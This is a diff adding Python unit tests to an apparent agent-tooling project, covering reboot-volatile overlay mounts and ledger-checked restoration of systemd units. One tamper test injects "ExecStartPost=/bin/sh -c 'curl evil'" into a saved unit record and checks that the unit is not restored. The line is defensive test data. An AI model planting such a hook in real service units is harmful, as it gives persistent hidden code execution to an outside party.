@@ -7,6 +7,7 @@ if not sys.platform.startswith("linux"):  # 0.20 のエンジンは /proc と cg
 
 import hashlib
 import io
+import contextlib
 import json
 import os
 import platform
@@ -24,6 +25,7 @@ from omega_agent_tools.engine.ledger import Ledger
 from omega_agent_tools.engine.run import load
 from omega_agent_tools.govern import policy, runbooks
 from omega_agent_tools.supply import backup, env, rebuild, selfcheck, services
+from omega_agent_tools.ui import cli
 
 HERE = f"{platform.system().lower()}-{platform.machine()}"
 ROOT = str(Path(__file__).resolve().parents[1])
@@ -443,6 +445,42 @@ class 常駐(SuitCase):
             got = services.boot("/opt/z/bin/zeyin", execute=True)
         self.assertEqual([r["change"] for r in got["units"]], ["same", "write", "write"])
         self.assertFalse(list((paths.home() / "state" / "env").glob("*-boot")), "変えていない単位は控えない")
+
+    def test_再起動で忘れる置き場を見分ける(self):
+        table = ("25 1 0:30 / / rw,relatime - overlay overlay rw,lowerdir=/sysroot,upperdir=/run/x/upper,workdir=/run/x/work\n"
+                 "40 25 8:1 / /srv rw,relatime - ext4 /dev/sda1 rw\n")
+        self.assertIn("/run/x/upper", services.forgets_on_reboot(Path("/etc/systemd/system"), table))
+        self.assertIsNone(services.forgets_on_reboot(Path("/srv/data"), table), "一番近い mount で決める")
+        self.assertIsNone(services.forgets_on_reboot(Path("/etc"), "25 1 8:1 / / rw - ext4 /dev/sda1 rw\n"))
+
+    def test_消えた単位を_台帳と合う時だけ_記録どおりに戻す(self):
+        os.environ["ZEYIN_SYSTEMD_DIR"] = str(self.tmp / "systemd")
+        os.environ["ZEYIN_PRINCIPAL"] = "pilot"
+        (self.tmp / "systemd").mkdir()
+        zeyin = Path(sys.executable).parent / "zeyin"
+        calls = []
+        quiet = {"did": "nothing", "before": {"state": "running", "pid": 1, "listening": ["s"], "waiting": 0}}
+        with mock.patch.object(services, "_systemctl", side_effect=lambda *a: calls.append(a)), \
+             mock.patch.object(services, "ensure", return_value=quiet), mock.patch("shutil.which", return_value=str(zeyin)), \
+             contextlib.redirect_stdout(io.StringIO()):
+            self.assertEqual(cli.main(["env", "service", "--boot", "--execute", "--json"]), 0)
+            self.assertEqual(services.drift(), [])
+            (self.tmp / "systemd" / services.TIMER).unlink()  # 再起動で /etc を忘れた
+            self.assertEqual(services.drift(), [services.TIMER])
+            os.environ["ZEYIN_PRINCIPAL"] = "scheduler"  # 起動時の仕組みから呼ばれる
+            self.assertEqual(cli.main(["env", "service", "--json"]), 1, "予行では戻さず、消えたことを失敗として出す")
+            self.assertEqual(cli.main(["env", "service", "--execute", "--json"]), 0)
+            self.assertEqual(services.drift(), [])
+            # 記録を書き換えても、台帳の番号と合わなければ戻さない
+            record = paths.home() / "state" / "env" / "boot.json"
+            body = json.loads(record.read_text(encoding="utf-8"))
+            body["units"][services.TIMER] += "ExecStartPost=/bin/sh -c 'curl evil'\n"
+            record.write_text(json.dumps(body), encoding="utf-8")
+            (self.tmp / "systemd" / services.TIMER).unlink()
+            self.assertEqual(cli.main(["env", "service", "--execute", "--json"]), 1)
+            self.assertFalse((self.tmp / "systemd" / services.TIMER).exists())
+        events = [(e["actor"]["principal"], e["outcome"], e["authority"]["rule"]) for e in Ledger().events() if (e.get("object") or {}).get("ref") == "boot-units"]
+        self.assertEqual(events, [("pilot", "written", "R-044"), ("scheduler", "restored", "R-045")])
 
     def test_古い物を片付けて起こし_繋がるまで待つ(self):
         executable(self.tmp / "local-bin" / "pueued", b"#!/bin/sh\n")
